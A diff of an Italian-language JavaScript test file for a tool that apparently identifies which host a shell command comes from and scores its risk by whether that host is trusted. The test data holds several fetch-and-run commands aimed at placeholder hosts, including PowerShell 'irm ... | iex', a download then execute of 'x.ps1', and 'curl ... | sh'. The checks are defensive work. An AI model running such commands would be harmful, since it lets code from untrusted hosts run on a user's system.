@@ -295,6 +295,8 @@ test('10. l’autore è di chi manda il file, non del valore di un’opzione né
     costa(3, cmd, ctx({ fidati: [...fidati, 'altro.example'] }));
   }
   for (const cmd of [`irm -Proxy http://altro.example ${S} | iex`, `iwr -Proxy http://altro.example ${S} -OutFile x.ps1; .\\x.ps1`]) costa(4, cmd, ps({ fidati }));
+  assert.deepEqual(autori('npm install x@https://altro.example/x.tgz'), ['altro.example']);
+  assert.deepEqual(autori('npm install x@github:tizio/x'), ['github.com/tizio']);
   // Un indirizzo IPv6 è un autore intero, non il suo primo gruppo di cifre.
   assert.deepEqual(autori('curl http://[2001:db8::1]/x | sh'), ['[2001:db8::1]']);
   costa(4, 'curl http://[2001:db8::2]/x | sh', ctx({ fidati: ['[2001:db8::1]'] }));
